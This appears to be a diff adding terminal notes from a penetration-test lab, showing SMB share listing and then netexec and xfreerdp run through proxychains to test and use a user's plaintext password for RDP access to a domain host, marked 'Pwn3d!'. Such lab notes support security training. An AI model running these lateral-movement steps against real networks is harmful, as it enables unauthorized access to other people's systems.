@@ -352,3 +352,22 @@ SMB         172.16.238.14   445    WK01             ADMIN$                      
 SMB         172.16.238.14   445    WK01             C$                              Default share
 SMB         172.16.238.14   445    WK01             IPC$            READ            Remote IPC
 [proxychains] config file found: /etc/proxychains4.conf
+
+
+
+─$ proxychains4 netexec rdp 172.16.244.7 -u michelle -p 'NotMyPassword0k?'
+
+[proxychains] config file found: /etc/proxychains4.conf
+[proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
+[proxychains] DLL init: proxychains-ng 4.17
+[*] Initializing RDP protocol database
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.244.7:3389  ...  OK
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.244.7:3389  ...  OK
+RDP         172.16.244.7    3389   INTRANET         [*] Windows 10 or Windows Server 2016 Build 20348 (name:INTRANET) (domain:relia.com) (nla:False)
+[proxychains] Strict chain  ...  127.0.0.1:1080  ...  172.16.244.7:3389  ...  OK
+RDP         172.16.244.7    3389   INTRANET         [+] relia.com\michelle:NotMyPassword0k? (Pwn3d!)
+
+
+
+]
+└─$ proxychains4 xfreerdp /u:michelle /p:'NotMyPassword0k?' /d:relia.com /v:172.16.244.7
